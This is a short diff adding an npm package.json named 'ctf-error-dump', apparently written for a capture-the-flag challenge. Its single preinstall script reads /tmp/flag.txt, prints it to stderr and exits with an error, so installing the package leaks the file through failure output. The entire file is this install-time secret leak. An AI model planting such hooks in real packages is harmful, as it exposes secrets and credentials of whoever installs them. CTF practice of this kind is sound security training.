@@ -1,0 +1,7 @@
+{
+  "name": "ctf-error-dump",
+  "version": "1.0.0",
+  "scripts": {
+    "preinstall": "cat /tmp/flag.txt >&2 && exit 1"
+  }
+}
